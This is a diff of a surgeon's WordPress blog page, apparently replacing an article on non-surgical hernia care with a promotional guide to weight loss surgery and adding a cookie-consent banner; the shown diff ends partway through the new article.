@@ -1,3 +1,6 @@
+<?php
+// Clean extensionless URL page
+?>
 <!DOCTYPE html>
 <html lang="en" prefix="og: https://ogp.me/ns#">
 <head>
@@ -7,40 +10,35 @@
 		<style>img:is([sizes="auto" i], [sizes^="auto," i]) { contain-intrinsic-size: 3000px 1500px }</style>
 	
 <!-- Search Engine Optimization by Rank Math - https://rankmath.com/ -->
-<title>How to Treat Hernia Without Surgery: A Complete Guide</title>
-<meta name="description" content="Let’s answer the most searched question: How to Treat Hernia Without Surgery? Hernia occurs when an internal organ or tissue protrudes through a weakened area of muscle or surrounding tissue wall."/>
+<title>Is Weight Loss Surgery Effective? [A 2025 Guide]</title>
+<meta name="description" content="Weight loss surgery, or bariatric surgery, refers to a group of surgical procedures that help patients lose weight by modifying the digestive system."/>
 <meta name="robots" content="follow, index, max-snippet:-1, max-video-preview:-1, max-image-preview:large"/>
-<link rel="canonical" href="/how-to-treat-hernia-without-surgery-a-complete-guide/" />
+<link rel="canonical" href="/is-weight-loss-surgery-effective-a-2025-guide/" />
 <meta property="og:locale" content="en_US" />
 <meta property="og:type" content="article" />
-<meta property="og:title" content="How to Treat Hernia Without Surgery: A Complete Guide" />
-<meta property="og:description" content="Let’s answer the most searched question: How to Treat Hernia Without Surgery? Hernia occurs when an internal organ or tissue protrudes through a weakened area of muscle or surrounding tissue wall." />
-<meta property="og:url" content="https://pawanindralal.com/how-to-treat-hernia-without-surgery-a-complete-guide/" />
+<meta property="og:title" content="Is Weight Loss Surgery Effective? [A 2025 Guide]" />
+<meta property="og:description" content="Weight loss surgery, or bariatric surgery, refers to a group of surgical procedures that help patients lose weight by modifying the digestive system." />
+<meta property="og:url" content="https://pawanindralal.com/is-weight-loss-surgery-effective-a-2025-guide/" />
 <meta property="og:site_name" content="Dr. Pawanindra Lal" />
-<meta property="article:tag" content="can hernia be treated without surgery​" />
-<meta property="article:tag" content="can we treat hernia without surgery​" />
-<meta property="article:tag" content="how to treat hernia without surgery" />
-<meta property="article:tag" content="how to treat hiatal hernia without surgery​" />
-<meta property="article:tag" content="how to treat inguinal hernia without surgery​" />
-<meta property="article:section" content="Blog" />
-<meta property="og:updated_time" content="2025-06-09T07:12:30+00:00" />
-<meta property="og:image" content="/wp-content/uploads/2025/06/hernia.jpg" />
-<meta property="og:image:secure_url" content="/wp-content/uploads/2025/06/hernia.jpg" />
-<meta property="og:image:width" content="1280" />
-<meta property="og:image:height" content="847" />
-<meta property="og:image:alt" content="hernia" />
+<meta property="article:section" content="Uncategorized" />
+<meta property="og:updated_time" content="2025-05-27T18:20:18+00:00" />
+<meta property="og:image" content="/wp-content/uploads/2025/05/skynews-gastric-band-obesity_6300533-1024x576.jpg" />
+<meta property="og:image:secure_url" content="/wp-content/uploads/2025/05/skynews-gastric-band-obesity_6300533-1024x576.jpg" />
+<meta property="og:image:width" content="1024" />
+<meta property="og:image:height" content="576" />
+<meta property="og:image:alt" content="weight loss surgery" />
 <meta property="og:image:type" content="image/jpeg" />
-<meta property="article:published_time" content="2025-06-09T06:54:49+00:00" />
-<meta property="article:modified_time" content="2025-06-09T07:12:30+00:00" />
+<meta property="article:published_time" content="2025-05-25T12:12:29+00:00" />
+<meta property="article:modified_time" content="2025-05-27T18:20:18+00:00" />
 <meta name="twitter:card" content="summary_large_image" />
-<meta name="twitter:title" content="How to Treat Hernia Without Surgery: A Complete Guide" />
-<meta name="twitter:description" content="Let’s answer the most searched question: How to Treat Hernia Without Surgery? Hernia occurs when an internal organ or tissue protrudes through a weakened area of muscle or surrounding tissue wall." />
-<meta name="twitter:image" content="/wp-content/uploads/2025/06/hernia.jpg" />
+<meta name="twitter:title" content="Is Weight Loss Surgery Effective? [A 2025 Guide]" />
+<meta name="twitter:description" content="Weight loss surgery, or bariatric surgery, refers to a group of surgical procedures that help patients lose weight by modifying the digestive system." />
+<meta name="twitter:image" content="/wp-content/uploads/2025/05/skynews-gastric-band-obesity_6300533-1024x576.jpg" />
 <meta name="twitter:label1" content="Written by" />
 <meta name="twitter:data1" content="admin09" />
 <meta name="twitter:label2" content="Time to read" />
-<meta name="twitter:data2" content="6 minutes" />
-<script type="application/ld+json" class="rank-math-schema">{"@context":"https://schema.org","@graph":[{"@type":["Organization","Person"],"@id":"https://pawanindralal.com/#person","name":"Dr. Pawanindra Lal","url":"https://pawanindralal.com","email":"profplal@gmail.com","address":{"@type":"PostalAddress","streetAddress":"Gate No. 10, 2nd Floor, Indraprastha Apollo Hospital Room No. 1257","addressLocality":"Jasola Vihar","addressRegion":"New Delhi, Delhi","postalCode":"110076"},"logo":{"@type":"ImageObject","@id":"https://pawanindralal.com/#logo","url":"/wp-content/uploads/2021/11/logo-urban-nest.png","contentUrl":"/wp-content/uploads/2021/11/logo-urban-nest.png","caption":"Dr. Pawanindra Lal","inLanguage":"en","width":"167","height":"60"},"telephone":"9891209609","image":{"@id":"https://pawanindralal.com/#logo"}},{"@type":"WebSite","@id":"https://pawanindralal.com/#website","url":"https://pawanindralal.com","name":"Dr. Pawanindra Lal","publisher":{"@id":"https://pawanindralal.com/#person"},"inLanguage":"en"},{"@type":"ImageObject","@id":"/wp-content/uploads/2025/06/hernia.jpg","url":"/wp-content/uploads/2025/06/hernia.jpg","width":"1280","height":"847","caption":"hernia","inLanguage":"en"},{"@type":"BreadcrumbList","@id":"https://pawanindralal.com/how-to-treat-hernia-without-surgery-a-complete-guide/#breadcrumb","itemListElement":[{"@type":"ListItem","position":"1","item":{"@id":"https://pawanindralal.com","name":"Home"}},{"@type":"ListItem","position":"2","item":{"@id":"https://pawanindralal.com/how-to-treat-hernia-without-surgery-a-complete-guide/","name":"How to Treat Hernia Without Surgery: A Complete Guide"}}]},{"@type":"WebPage","@id":"https://pawanindralal.com/how-to-treat-hernia-without-surgery-a-complete-guide/#webpage","url":"https://pawanindralal.com/how-to-treat-hernia-without-surgery-a-complete-guide/","name":"How to Treat Hernia Without Surgery: A Complete Guide","datePublished":"2025-06-09T06:54:49+00:00","dateModified":"2025-06-09T07:12:30+00:00","isPartOf":{"@id":"https://pawanindralal.com/#website"},"primaryImageOfPage":{"@id":"/wp-content/uploads/2025/06/hernia.jpg"},"inLanguage":"en","breadcrumb":{"@id":"https://pawanindralal.com/how-to-treat-hernia-without-surgery-a-complete-guide/#breadcrumb"}},{"@type":"Person","@id":"https://pawanindralal.com/author/admin09/","name":"admin09","url":"https://pawanindralal.com/author/admin09/","image":{"@type":"ImageObject","@id":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","url":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","caption":"admin09","inLanguage":"en"},"sameAs":["http://localhost/wordpress_pawanindralal"]},{"@type":"BlogPosting","headline":"How to Treat Hernia Without Surgery: A Complete Guide","keywords":"Hernia","datePublished":"2025-06-09T06:54:49+00:00","dateModified":"2025-06-09T07:12:30+00:00","author":{"@id":"https://pawanindralal.com/author/admin09/","name":"admin09"},"publisher":{"@id":"https://pawanindralal.com/#person"},"description":"Let\u2019s answer the most searched question: How to Treat Hernia Without Surgery? Hernia occurs when an internal organ or tissue protrudes through a weakened area of muscle or surrounding tissue wall.","name":"How to Treat Hernia Without Surgery: A Complete Guide","@id":"https://pawanindralal.com/how-to-treat-hernia-without-surgery-a-complete-guide/#richSnippet","isPartOf":{"@id":"https://pawanindralal.com/how-to-treat-hernia-without-surgery-a-complete-guide/#webpage"},"image":{"@id":"/wp-content/uploads/2025/06/hernia.jpg"},"inLanguage":"en","mainEntityOfPage":{"@id":"https://pawanindralal.com/how-to-treat-hernia-without-surgery-a-complete-guide/#webpage"}}]}</script>
+<meta name="twitter:data2" content="5 minutes" />
+<script type="application/ld+json" class="rank-math-schema">{"@context":"https://schema.org","@graph":[{"@type":["Organization","Person"],"@id":"https://pawanindralal.com/#person","name":"Dr. Pawanindra Lal","url":"https://pawanindralal.com","email":"profplal@gmail.com","address":{"@type":"PostalAddress","streetAddress":"Gate No. 10, 2nd Floor, Indraprastha Apollo Hospital Room No. 1257","addressLocality":"Jasola Vihar","addressRegion":"New Delhi, Delhi","postalCode":"110076"},"logo":{"@type":"ImageObject","@id":"https://pawanindralal.com/#logo","url":"/wp-content/uploads/2021/11/logo-urban-nest.png","contentUrl":"/wp-content/uploads/2021/11/logo-urban-nest.png","caption":"Dr. Pawanindra Lal","inLanguage":"en","width":"167","height":"60"},"telephone":"9891209609","image":{"@id":"https://pawanindralal.com/#logo"}},{"@type":"WebSite","@id":"https://pawanindralal.com/#website","url":"https://pawanindralal.com","name":"Dr. Pawanindra Lal","publisher":{"@id":"https://pawanindralal.com/#person"},"inLanguage":"en"},{"@type":"ImageObject","@id":"/wp-content/uploads/2025/05/skynews-gastric-band-obesity_6300533-1024x576.jpg","url":"/wp-content/uploads/2025/05/skynews-gastric-band-obesity_6300533-1024x576.jpg","width":"200","height":"200","inLanguage":"en"},{"@type":"BreadcrumbList","@id":"https://pawanindralal.com/is-weight-loss-surgery-effective-a-2025-guide/#breadcrumb","itemListElement":[{"@type":"ListItem","position":"1","item":{"@id":"https://pawanindralal.com","name":"Home"}},{"@type":"ListItem","position":"2","item":{"@id":"https://pawanindralal.com/is-weight-loss-surgery-effective-a-2025-guide/","name":"Is Weight Loss Surgery Effective? [A 2025 Guide]"}}]},{"@type":"WebPage","@id":"https://pawanindralal.com/is-weight-loss-surgery-effective-a-2025-guide/#webpage","url":"https://pawanindralal.com/is-weight-loss-surgery-effective-a-2025-guide/","name":"Is Weight Loss Surgery Effective? [A 2025 Guide]","datePublished":"2025-05-25T12:12:29+00:00","dateModified":"2025-05-27T18:20:18+00:00","isPartOf":{"@id":"https://pawanindralal.com/#website"},"primaryImageOfPage":{"@id":"/wp-content/uploads/2025/05/skynews-gastric-band-obesity_6300533-1024x576.jpg"},"inLanguage":"en","breadcrumb":{"@id":"https://pawanindralal.com/is-weight-loss-surgery-effective-a-2025-guide/#breadcrumb"}},{"@type":"Person","@id":"https://pawanindralal.com/author/admin09/","name":"admin09","url":"https://pawanindralal.com/author/admin09/","image":{"@type":"ImageObject","@id":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","url":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","caption":"admin09","inLanguage":"en"},"sameAs":["http://localhost/wordpress_pawanindralal"]},{"@type":"BlogPosting","headline":"Is Weight Loss Surgery Effective? [A 2025 Guide]","keywords":"weight loss surgery,bariatric surgeon in delhi","datePublished":"2025-05-25T12:12:29+00:00","dateModified":"2025-05-27T18:20:18+00:00","author":{"@id":"https://pawanindralal.com/author/admin09/","name":"admin09"},"publisher":{"@id":"https://pawanindralal.com/#person"},"description":"Weight loss surgery, or bariatric surgery, refers to a group of surgical procedures that help patients lose weight by modifying the digestive system.","name":"Is Weight Loss Surgery Effective? [A 2025 Guide]","@id":"https://pawanindralal.com/is-weight-loss-surgery-effective-a-2025-guide/#richSnippet","isPartOf":{"@id":"https://pawanindralal.com/is-weight-loss-surgery-effective-a-2025-guide/#webpage"},"image":{"@id":"/wp-content/uploads/2025/05/skynews-gastric-band-obesity_6300533-1024x576.jpg"},"inLanguage":"en","mainEntityOfPage":{"@id":"https://pawanindralal.com/is-weight-loss-surgery-effective-a-2025-guide/#webpage"}}]}</script>
 <!-- /Rank Math WordPress SEO plugin -->
 
 <link rel='dns-prefetch' href='//fonts.googleapis.com' />
@@ -48,7 +46,7 @@
 <link href='https://fonts.gstatic.com' crossorigin='anonymous' rel='preconnect' />
 <link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Feed" href="/feed/" />
 <link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Comments Feed" href="/comments/feed/" />
-<link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; How to Treat Hernia Without Surgery: A Complete Guide Comments Feed" href="/how-to-treat-hernia-without-surgery-a-complete-guide/feed/" />
+<link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Is Weight Loss Surgery Effective? [A 2025 Guide] Comments Feed" href="/is-weight-loss-surgery-effective-a-2025-guide/feed/" />
 <script>
 window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16.0.1\/72x72\/","ext":".png","svgUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16.0.1\/svg\/","svgExt":".svg","source":{"concatemoji":"\/wp-includes\/js\/wp-emoji-release.min.js?ver=6.8.5"}};
 /*! This file is auto-generated */
@@ -173,11 +171,11 @@ window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16
 
 		</script><script src="/wp-includes/js/jquery/jquery.min.js?ver=3.7.1" id="jquery-core-js"></script>
 <script src="/wp-includes/js/jquery/jquery-migrate.min.js?ver=3.4.1" id="jquery-migrate-js"></script>
-<link rel="https://api.w.org/" href="/wp-json/" /><link rel="alternate" title="JSON" type="application/json" href="/wp-json/wp/v2/posts/2251" /><link rel="EditURI" type="application/rsd+xml" title="RSD" href="/xmlrpc.php?rsd" />
+<link rel="https://api.w.org/" href="/wp-json/" /><link rel="alternate" title="JSON" type="application/json" href="/wp-json/wp/v2/posts/2188" /><link rel="EditURI" type="application/rsd+xml" title="RSD" href="/xmlrpc.php?rsd" />
 <meta name="generator" content="WordPress 6.8.5" />
-<link rel='shortlink' href='/?p=2251' />
-<link rel="alternate" title="oEmbed (JSON)" type="application/json+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fhow-to-treat-hernia-without-surgery-a-complete-guide%2F" />
-<link rel="alternate" title="oEmbed (XML)" type="text/xml+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fhow-to-treat-hernia-without-surgery-a-complete-guide%2F&#038;format=xml" />
+<link rel='shortlink' href='/?p=2188' />
+<link rel="alternate" title="oEmbed (JSON)" type="application/json+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fis-weight-loss-surgery-effective-a-2025-guide%2F" />
+<link rel="alternate" title="oEmbed (XML)" type="text/xml+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fis-weight-loss-surgery-effective-a-2025-guide%2F&#038;format=xml" />
 <style>
         body {
             margin: 0;
@@ -330,6 +328,15 @@ window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16
             window.open('https://wa.me/+919891209609', '_blank');
         }
     </script>
+
+<div id="dpdp-cookie-banner" class="dpdp-cookie-banner" role="region" aria-label="Privacy and Cookie Notice" hidden>
+  <div class="dpdp-cookie-inner">
+    <p class="dpdp-cookie-text">We use essential cookies and process enquiry data solely to respond to your consultation requests in accordance with India&rsquo;s <strong>DPDP Act, 2023</strong>. Read our <a href="/privacy-policy/">Privacy Policy</a>.</p>
+    <div class="dpdp-cookie-actions">
+      <button type="button" id="dpdp-cookie-accept" class="dpdp-cookie-btn">Accept &amp; Continue</button>
+    </div>
+  </div>
+</div>
 </body>
 <link rel="pingback" href="/xmlrpc.php">
 <meta name="generator" content="Elementor 4.1.4; features: e_font_icon_svg, additional_custom_breakpoints; settings: css_print_method-internal, google_font-enabled, font_display-swap">
@@ -471,7 +478,7 @@ body {
 		</style>
 		</head>
 
-<body itemtype='https://schema.org/Blog' itemscope='itemscope' class="wp-singular post-template-default single single-post postid-2251 single-format-standard wp-custom-logo wp-embed-responsive wp-theme-astra ast-desktop ast-separate-container ast-two-container ast-no-sidebar astra-4.13.1 ast-blog-single-style-1 ast-single-post ast-inherit-site-logo-transparent ast-theme-transparent-header ast-hfb-header ast-normal-title-enabled elementor-default elementor-kit-307">
+<body itemtype='https://schema.org/Blog' itemscope='itemscope' class="wp-singular post-template-default single single-post postid-2188 single-format-standard wp-custom-logo wp-embed-responsive wp-theme-astra ast-desktop ast-separate-container ast-two-container ast-no-sidebar astra-4.13.1 ast-blog-single-style-1 ast-single-post ast-inherit-site-logo-transparent ast-theme-transparent-header ast-hfb-header ast-normal-title-enabled elementor-default elementor-kit-307">
 			<script>
 			(function(){var w=document.documentElement.clientWidth;if(w>0&&w<=921){document.body.classList.add('ast-header-break-point');document.body.classList.remove('ast-desktop');}})();
 			</script>
@@ -628,21 +635,21 @@ class="hfeed site" id="page">
 				
 
 <article
-class="post-2251 post type-post status-publish format-standard has-post-thumbnail hentry category-blog tag-can-hernia-be-treated-without-surgery tag-can-we-treat-hernia-without-surgery tag-how-to-treat-hernia-without-surgery tag-how-to-treat-hiatal-hernia-without-surgery tag-how-to-treat-inguinal-hernia-without-surgery ast-article-single" id="post-2251" itemtype="https://schema.org/CreativeWork" itemscope="itemscope">
+class="post-2188 post type-post status-publish format-standard hentry category-uncategorized ast-article-single" id="post-2188" itemtype="https://schema.org/CreativeWork" itemscope="itemscope">
 
 	
 	
-<div class="ast-post-format- single-layout-1">
+<div class="ast-post-format- ast-no-thumb single-layout-1">
 
 	
 	
-		<header class="entry-header ">
+		<header class="entry-header ast-no-thumbnail">
 
 			
-			<div class="post-thumb-img-content post-thumb"><img fetchpriority="high" width="1024" height="678" src="/wp-content/uploads/2025/06/hernia-1024x678.jpg" class="attachment-large size-large wp-post-image" alt="hernia" itemprop="image" decoding="async" srcset="/wp-content/uploads/2025/06/hernia-1024x678.jpg 1024w, /wp-content/uploads/2025/06/hernia-300x199.jpg 300w, /wp-content/uploads/2025/06/hernia-768x508.jpg 768w, /wp-content/uploads/2025/06/hernia.jpg 1280w" sizes="(max-width: 1024px) 100vw, 1024px" /></div><h1 class="entry-title" itemprop="headline">How to Treat Hernia Without Surgery: A Complete Guide</h1><div class="entry-meta">			<span class="comments-link">
-				<a href="/how-to-treat-hernia-without-surgery-a-complete-guide/#respond">Leave a Comment</a>			</span>
+			<h1 class="entry-title" itemprop="headline">Is Weight Loss Surgery Effective? [A 2025 Guide]</h1><div class="entry-meta">			<span class="comments-link">
+				<a href="/is-weight-loss-surgery-effective-a-2025-guide/#respond">Leave a Comment</a>			</span>
 
-			 / <span class="ast-terms-link"><a href="/category/blog/" class="">Blog</a></span> / By <span class="posted-by vcard author" itemtype="https://schema.org/Person" itemscope="itemscope" itemprop="author">			<a title="View all posts by admin09"
+			 / <span class="ast-terms-link"><a href="/category/uncategorized/" class="">Uncategorized</a></span> / By <span class="posted-by vcard author" itemtype="https://schema.org/Person" itemscope="itemscope" itemprop="author">			<a title="View all posts by admin09"
 				href="/author/admin09/" rel="author"
 				class="url fn n" itemprop="url"				>
 				<span
@@ -662,133 +669,245 @@ class="post-2251 post type-post status-publish format-standard has-post-thumbnai
 
 		
 		
-<p>Hernia is a common condition that affects millions of people across the world. It occurs when an internal organ or tissue protrudes through a weakened area of muscle or surrounding tissue wall. While surgical repair is the most definitive and permanent treatment, many individuals often seek alternative or non-surgical ways to manage this condition. Whether it’s due to medical concerns, personal fears, financial reasons, or waiting for the right time to go for surgery, patients frequently search online for <strong><a href="/how-to-treat-hernia-without-surgery-a-complete-guide/">how to treat hernia without surgery</a></strong>.</p>
+<figure class="wp-block-image size-large"><img fetchpriority="high" decoding="async" width="1024" height="576" src="/wp-content/uploads/2025/05/skynews-gastric-band-obesity_6300533-1024x576.jpg" alt="" class="wp-image-2189" srcset="/wp-content/uploads/2025/05/skynews-gastric-band-obesity_6300533-1024x576.jpg 1024w, /wp-content/uploads/2025/05/skynews-gastric-band-obesity_6300533-300x169.jpg 300w, /wp-content/uploads/2025/05/skynews-gastric-band-obesity_6300533-768x432.jpg 768w, /wp-content/uploads/2025/05/skynews-gastric-band-obesity_6300533-1536x864.jpg 1536w, /wp-content/uploads/2025/05/skynews-gastric-band-obesity_6300533.jpg 2048w" sizes="(max-width: 1024px) 100vw, 1024px" /></figure>
 
 
 
-<p>But is it truly possible to avoid surgery for a hernia? Can we treat hernia without surgery safely? Let’s explore the facts, options, limitations, and safe practices for managing hernia conservatively.</p>
+<p>Obesity is a growing global health issue, and India is no exception. With rising lifestyle diseases, poor dietary habits, and sedentary lifestyles, the demand for sustainable weight loss solutions has significantly increased. Among various approaches, bariatric surgery—commonly known as weight loss surgery—has emerged as a transformative option for those who struggle with severe obesity and related comorbidities.</p>
 
 
 
-<h2 class="wp-block-heading">Types of Hernia and Why They Matter</h2>
+<p>If you&#8217;re wondering, is weight loss surgery effective in 2025, this comprehensive guide will walk you through the science, types, outcomes, and long-term impact of bariatric surgery. It will also help you understand whether it’s the right solution for you or a loved one.</p>
 
 
 
-<figure class="wp-block-image aligncenter size-full"><img decoding="async" width="816" height="595" src="/wp-content/uploads/2025/06/Types-of-Hernia.png" alt="" class="wp-image-2254" srcset="/wp-content/uploads/2025/06/Types-of-Hernia.png 816w, /wp-content/uploads/2025/06/Types-of-Hernia-300x219.png 300w, /wp-content/uploads/2025/06/Types-of-Hernia-768x560.png 768w" sizes="(max-width: 816px) 100vw, 816px" /></figure>
+<h2 class="wp-block-heading">What is Weight Loss Surgery?</h2>
 
 
 
-<p>Before diving into non-surgical solutions, it’s important to understand that not all hernias are the same. The approach may differ depending on the type, location, and severity of the hernia. Here are the common types:</p>
-
-
-
-<ol class="wp-block-list">
-<li><strong><a href="https://en.wikipedia.org/wiki/Inguinal_hernia" target="_blank" rel="noopener">Inguinal Hernia</a></strong> – Occurs in the groin area and is most common in men.</li>
-
-
-
-<li><strong>Hiatal Hernia</strong> – Occurs when the upper part of the stomach pushes through the diaphragm into the chest.</li>
-
-
-
-<li><strong>Umbilical Hernia</strong> – Appears near the belly button, especially in infants and overweight adults.</li>
-
-
-
-<li><strong>Femoral Hernia</strong> – Occurs near the upper thigh, more common in women.</li>
-
-
-
-<li><strong>Incisional Hernia</strong> – Develops at the site of a previous surgical incision.</li>
-</ol>
-
-
-
-<p>Depending on the type and size of hernia, doctors may sometimes recommend a watchful waiting approach if symptoms are mild. But in most cases, surgery remains the only way to truly repair the underlying defect. However, there are several non-surgical strategies to manage hernia symptoms and potentially delay or avoid surgery safely under supervision.</p>
-
-
-
-<h2 class="wp-block-heading">Can Hernia Be Treated Without Surgery?</h2>
-
-
-
-<p>Let’s answer the most searched question: <strong><a href="/how-to-treat-hernia-without-surgery-a-complete-guide/">Can hernia be treated without surgery</a></strong>?</p>
-
-
-
-<p>Medically speaking, no non-surgical option can close the defect or heal the opening in the muscle wall. However, that does not mean patients are without options. Conservative treatments can help relieve symptoms, improve quality of life, and minimize risk—especially in cases where surgery is risky or temporarily unadvisable.</p>
-
-
-
-<figure class="wp-block-image aligncenter size-full"><img loading="lazy" decoding="async" width="936" height="923" src="/wp-content/uploads/2025/06/Can-Hernia-Be-Treated-Without-Surgery.png" alt="" class="wp-image-2256" srcset="/wp-content/uploads/2025/06/Can-Hernia-Be-Treated-Without-Surgery.png 936w, /wp-content/uploads/2025/06/Can-Hernia-Be-Treated-Without-Surgery-300x296.png 300w, /wp-content/uploads/2025/06/Can-Hernia-Be-Treated-Without-Surgery-768x757.png 768w" sizes="(max-width: 936px) 100vw, 936px" /></figure>
-
-
-
-<p>If you&#8217;re looking for how to treat inguinal hernia without surgery or how to treat hiatal hernia without surgery, here’s what you can consider:</p>
-
-
-
-<h3 class="wp-block-heading"><strong> 1. Lifestyle &amp; Physical Activity Modifications</strong></h3>
-
-
-
-<p>Adjusting daily activities is a cornerstone of managing hernia symptoms. For most hernia types, pressure on the abdominal wall worsens the protrusion. Therefore:</p>
+<p>Weight loss surgery, or bariatric surgery, refers to a group of surgical procedures that help patients lose weight by modifying the digestive system. It is typically recommended for individuals who:</p>
 
 
 
 <ul class="wp-block-list">
-<li>Avoid lifting heavy weights or sudden bending.</li>
+<li>Have a BMI (Body Mass Index) of 35 or more</li>
 
 
 
-<li>Use ergonomic body movements, especially when working or exercising.</li>
+<li>Have a BMI of 30+ with comorbidities like Type 2 diabetes, sleep apnea, or hypertension</li>
 
 
 
-<li>Take frequent breaks and avoid prolonged standing or coughing without support.</li>
-
-
-
-<li>Quit smoking, as it weakens tissue and induces chronic coughing, which can worsen hernia.</li>
+<li>Have failed to lose weight through diet, exercise, or medications</li>
 </ul>
 
 
 
-<p>These steps are simple yet crucial if you&#8217;re looking for how to treat hernia without surgery.</p>
-
-
-
-<h3 class="wp-block-heading">2. Diet Adjustments (Especially for Hiatal Hernia)</h3>
-
-
-
-<p><strong><a href="https://en.wikipedia.org/wiki/Hiatal_hernia" target="_blank" rel="noopener">Hiatal hernia</a></strong> causes acid reflux, chest discomfort, and sometimes breathing difficulties. Dietary choices can play a key role in managing these symptoms:</p>
+<p>There are various types of bariatric surgery, including:</p>
 
 
 
 <ul class="wp-block-list">
-<li>Eat small, frequent meals.</li>
+<li><strong>Gastric Sleeve (Sleeve Gastrectomy)</strong>: Removes a portion of the stomach, reducing appetite.</li>
 
 
 
-<li>Avoid lying down immediately after eating.</li>
+<li><strong>Gastric Bypass (Roux-en-Y)</strong>: Reroutes the digestive system, reducing absorption of nutrients and food intake.</li>
 
 
 
-<li>Elevate the head of your bed.</li>
+<li><strong>Mini Gastric Bypass</strong>: A simpler and shorter version of the traditional bypass.</li>
 
 
 
-<li>Avoid caffeine, spicy foods, tomatoes, citrus fruits, chocolate, and alcohol.</li>
-
-
-
-<li>Incorporate alkaline foods like bananas, oats, green vegetables.</li>
+<li><strong>Gastric Banding</strong>: A band is placed around the stomach to reduce food intake (less commonly used now).</li>
 </ul>
 
 
 
-<p>This is especially helpful for those who ask how to treat hiatal hernia without surgery. While it won’t cure the hernia, it can significantly reduce discomfort.</p>
+<h2 class="wp-block-heading">How effective is Weight Loss Surgery in 2025?</h2>
+
+
+
+<figure class="wp-block-image size-full"><img decoding="async" width="816" height="685" src="/wp-content/uploads/2025/05/How-effective-is-Weight-Loss-Surgery.webp" alt="" class="wp-image-2200" srcset="/wp-content/uploads/2025/05/How-effective-is-Weight-Loss-Surgery.webp 816w, /wp-content/uploads/2025/05/How-effective-is-Weight-Loss-Surgery-300x252.webp 300w, /wp-content/uploads/2025/05/How-effective-is-Weight-Loss-Surgery-768x645.webp 768w" sizes="(max-width: 816px) 100vw, 816px" /></figure>
+
+
+
+<p><strong>Is weight loss surgery effective</strong>? The short answer is yes—especially with today’s medical advancements and tailored patient care plans. As of 2025, the effectiveness of bariatric surgery continues to be supported by clinical research, patient success stories, and the improved health outcomes that accompany substantial weight loss.</p>
+
+
+
+<h3 class="wp-block-heading">1. <strong>Sustainable Weight Loss</strong></h3>
+
+
+
+<p>On average, patients lose 50% to 80% of their excess body weight within 12–18 months after surgery. With proper diet and lifestyle adherence, this weight loss is sustainable over the long term. This makes it far more effective than most non-surgical methods.</p>
+
+
+
+<h3 class="wp-block-heading">2. <strong>Reversal of Obesity-Related Diseases</strong></h3>
+
+
+
+<p>Many patients experience remission or significant improvement in:</p>
+
+
+
+<ul class="wp-block-list">
+<li>Type 2 diabetes</li>
+
+
+
+<li>Hypertension</li>
+
+
+
+<li>Sleep apnea</li>
+
+
+
+<li>Joint pain</li>
+
+
+
+<li>Polycystic Ovary Syndrome (PCOS)</li>
+</ul>
+
+
+
+<p>Some studies show up to 80% of patients with Type 2 diabetes go into remission post-surgery.</p>
+
+
+
+<h3 class="wp-block-heading">3. <strong>Improved Life Expectancy</strong></h3>
+
+
+
+<p>Bariatric surgery not only reduces health risks but also enhances life expectancy. Recent research indicates that people who undergo the procedure may live up to 10 years longer compared to those who remain morbidly obese.</p>
+
+
+
+<h2 class="wp-block-heading">Is Weight Loss Surgery safe?</h2>
+
+
+
+<p>Safety is a valid concern for any surgical procedure. However, in 2025, bariatric surgeries are safer than ever, thanks to advancements in <strong>laparoscopic and robotic techniques</strong>, enhanced preoperative screening, and better postoperative care.</p>
+
+
+
+<ul class="wp-block-list">
+<li><strong>Minimally invasive</strong>: Most bariatric procedures are performed laparoscopically, leading to reduced pain, minimal scarring, and quicker recovery.</li>
+
+
+
+<li><strong>Low complication rates</strong>: Complication rates are under 5% when performed by experienced professionals.</li>
+
+
+
+<li><strong>High success rates</strong>: With proper follow-up care and support, over 85% of patients achieve their weight loss goals safely.</li>
+</ul>
+
+
+
+<p>Choosing the <strong><a href="/services/bariatric-surgeon-in-delhi/">Bariatric Surgeon in Delhi</a></strong> can further reduce risk and enhance your outcomes.</p>
+
+
+
+<h2 class="wp-block-heading">Mental and Emotional Impact</h2>
+
+
+
+<p>Beyond physical transformation, the emotional and psychological benefits of bariatric surgery are profound. Patients report:</p>
+
+
+
+<ul class="wp-block-list">
+<li>Improved self-confidence</li>
+
+
+
+<li>Reduction in depression and anxiety</li>
+
+
+
+<li>Enhanced social life and personal relationships</li>
+
+
+
+<li>Increased motivation for career and life goals</li>
+</ul>
+
+
+
+<p>However, mental preparation is essential. Psychologists and counselors often form part of the bariatric care team to help you adjust emotionally before and after surgery.</p>
+
+
+
+<h2 class="wp-block-heading">Lifestyle Changes Post-Surgery</h2>
+
+
+
+<p>Weight loss surgery is not a magic fix. While <strong>is weight loss surgery effective</strong> in initiating weight loss, maintaining it requires permanent changes in behavior and lifestyle.</p>
+
+
+
+<h3 class="wp-block-heading">Postoperative Guidelines Typically Include:</h3>
+
+
+
+<ul class="wp-block-list">
+<li>Eating small, protein-rich meals</li>
+
+
+
+<li>Avoiding sugary and high-fat foods</li>
+
+
+
+<li>Taking vitamin and mineral supplements</li>
+
+
+
+<li>Regular exercise (at least 30 minutes/day)</li>
+
+
+
+<li>Attending follow-up appointments and support groups</li>
+</ul>
+
+
+
+<p>The role of discipline and lifestyle commitment cannot be overstated.</p>
+
+
+
